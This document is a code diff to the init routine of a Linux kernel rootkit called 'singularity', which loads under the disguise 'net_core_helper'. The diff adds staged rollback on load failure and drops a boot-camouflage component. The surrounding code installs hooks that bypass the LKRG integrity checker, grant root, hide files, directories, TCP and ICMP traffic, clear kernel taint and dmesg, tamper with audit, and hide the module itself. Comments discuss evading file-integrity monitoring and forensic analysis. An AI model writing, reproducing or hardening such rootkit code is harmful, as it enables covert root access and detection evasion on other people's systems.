@@ -18,7 +18,6 @@
 #include "include/lkrg_bypass.h"
 #include "include/sysrq_hook.h"
 #include "include/selfdefense.h"
-#include "include/boot_camouflage.h"
 #include "include/mem_hide.h"
 
 static void sd_snapshot_all(void)
@@ -115,9 +114,21 @@ static void sd_snapshot_all(void)
     sd_protect_symbol("__x64_sys_ia32_pwrite64");
 }
 
+/* Every init step is a slot in a fixed order; `stage` counts the completed
+ * slots and a failure unwinds them in reverse. Without this, module_init
+ * returning non-zero makes do_init_module() jump to fail: and call
+ * free_module(), which unmaps MOD_TEXT — any ftrace_ops already registered
+ * (lkrg_bypass, the selfdefense bootstrap and core hooks) stays linked in
+ * ftrace_ops_list with ops->func pointing into the unmapped image. The error
+ * itself is accumulated as before (any failing step still fails the load);
+ * the addition is the rollback. Keep this unwinding block in sync with
+ * singularity_exit(). */
+#define NCH_STAGE_MAX 20
+
 static int __init singularity_init(void)
 {
     int ret = 0;
+    int stage = 0;
 
     /* v6 F3.1: record our text range FIRST — nch_self() must be correct
      * before any ftrace hook (lkrg_bypass, selfdefense) is installed. */
@@ -127,86 +138,189 @@ static int __init singularity_init(void)
      * (direct addr — resolve_sym can't run before the bootstrap hook). */
 
 #ifndef SELFDEF_OFF
-    ret = sd_bootstrap_kprobe_hook();
-#else
-    ret = 0;
+    if (sd_bootstrap_kprobe_hook())
+        goto fail;
 #endif
-    if (ret) return ret;
+    stage = 1;
 
 #ifndef LKRG_OFF
-    ret = lkrg_bypass_init();
+    ret |= lkrg_bypass_init();
+    if (ret) goto fail;
 #endif
-    if (ret) return ret;
+    stage = 2;
 
     sd_snapshot_all();
 
 #ifndef SELFDEF_OFF
-    ret = selfdefense_init();
+    ret |= selfdefense_init();
+    if (ret) goto fail;
 #endif
-    if (ret) return ret;
+    stage = 3;
 
 #ifndef CORE_MIN
     ret |= reset_tainted_init();
+    if (ret) goto fail;
 #endif
+    stage = 4;
 #ifndef CORE_MIN
     ret |= hiding_open_init();
+    if (ret) goto fail;
 #endif
+    stage = 5;
 #ifndef CORE_MIN
     ret |= become_root_init();
+    if (ret) goto fail;
 #endif
+    stage = 6;
 #ifndef CORE_MIN
     ret |= hiding_directory_init();
+    if (ret) goto fail;
 #endif
+    stage = 7;
 #ifndef CORE_MIN
 #ifndef HIDSTAT_OFF
     ret |= hiding_stat_init();
+    if (ret) goto fail;
 #endif
 #endif
+    stage = 8;
 #ifndef CORE_MIN
 #ifndef HIDTCP_OFF
     ret |= hiding_tcp_init();
+    if (ret) goto fail;
 #endif
 #endif
+    stage = 9;
 #ifndef CTD_OFF
     ret |= clear_taint_dmesg_init();
+    if (ret) goto fail;
 #endif
+    stage = 10;
 #ifndef CORE_MIN
     ret |= hooks_write_init();
+    if (ret) goto fail;
 #endif
+    stage = 11;
 #ifndef CORE_MIN
     ret |= hiding_chdir_init();
+    if (ret) goto fail;
 #endif
+    stage = 12;
 #ifndef CORE_MIN
     ret |= hiding_readlink_init();
+    if (ret) goto fail;
 #endif
+    stage = 13;
 #ifndef CORE_MIN
     ret |= bpf_hook_init();
+    if (ret) goto fail;
 #endif
+    stage = 14;
 #ifndef CORE_MIN
     ret |= hiding_icmp_init();
+    if (ret) goto fail;
 #endif
+    stage = 15;
 #ifndef CORE_MIN
     ret |= trace_pid_init();
+    if (ret) goto fail;
 #endif
+    stage = 16;
 #ifndef CORE_MIN
     ret |= hooking_audit_init();
+    if (ret) goto fail;
 #endif
+    stage = 17;
 #ifndef CORE_MIN
     ret |= taskstats_hook_init();
+    if (ret) goto fail;
 #endif
+    stage = 18;
 #ifndef MEMHIDE_OFF
     ret |= mem_hide_init();
+    if (ret) goto fail;
 #endif
-    /* boot_camouflage_init(): v6 F2 — PERMANENTLY DISABLED.
-     * Two host crashes (v6.1 d_path hot-path; v6.2 inode-compare still
-     * crashes — hooking __x64_sys_read via ftrace IPMODIFY is not safe
-     * on this kernel). Documented as known limitation: initrd size/md5
-     * remain visible to FIM. F1 (zero disk artifacts) covers the
-     * primary forensic surface. */
+    stage = 19;
+
+    /* boot_camouflage: not built (see Makefile). Hooking __x64_sys_read via
+     * ftrace IPMODIFY crashed the host twice; the read hook in
+     * clear_taint_dmesg covers the same files. Known limitation: initrd
+     * size/md5 stay visible to FIM.
+     */
 #ifndef CORE_MIN
     ret |= sysrq_hook_init();
+    if (ret) goto fail;
 #endif
+    stage = NCH_STAGE_MAX;
+
     module_hide_current_deferred();
+    return 0;
+
+fail:
+    pr_warn("net_core_helper: init failed (stage %d, %d), unwinding\n",
+            stage, ret);
+#ifndef CORE_MIN
+    if (stage >= 20)
+        sysrq_hook_exit();
+#endif
+#ifndef MEMHIDE_OFF
+    if (stage >= 19)
+        mem_hide_exit();
+#endif
+#ifndef CORE_MIN
+    if (stage >= 18)
+        taskstats_hook_exit();
+    if (stage >= 17)
+        hooking_audit_exit();
+    if (stage >= 16)
+        trace_pid_cleanup();
+    if (stage >= 15)
+        hiding_icmp_exit();
+    if (stage >= 14)
+        bpf_hook_exit();
+    if (stage >= 13)
+        hiding_readlink_exit();
+    if (stage >= 12)
+        hiding_chdir_exit();
+    if (stage >= 11)
+        hooks_write_exit();
+#endif
+#ifndef CTD_OFF
+    if (stage >= 10)
+        clear_taint_dmesg_exit();
+#endif
+#ifndef CORE_MIN
+#ifndef HIDTCP_OFF
+    if (stage >= 9)
+        hiding_tcp_exit();
+#endif
+#endif
+#ifndef CORE_MIN
+#ifndef HIDSTAT_OFF
+    if (stage >= 8)
+        hiding_stat_exit();
+#endif
+#endif
+#ifndef CORE_MIN
+    if (stage >= 7)
+        hiding_directory_exit();
+    if (stage >= 6)
+        become_root_exit();
+    if (stage >= 5)
+        hiding_open_exit();
+    if (stage >= 4)
+        reset_tainted_exit();
+#endif
+#ifndef SELFDEF_OFF
+    if (stage >= 3)
+        selfdefense_exit();
+    else if (stage >= 1)
+        sd_bootstrap_kprobe_unhook();
+#endif
+#ifndef LKRG_OFF
+    if (stage >= 2)
+        lkrg_bypass_exit();
+#endif
     return ret;
 }
 
@@ -217,7 +331,6 @@ static void __exit singularity_exit(void)
      * selfdefense_exit() unregistered a bootstrap ftrace_ops that was never
      * registered (func_hash == NULL) and oopsed the rmmod path. */
     module_hide_cancel_deferred();
-    boot_camouflage_exit();
 #ifndef MEMHIDE_OFF
     mem_hide_exit();
 #endif
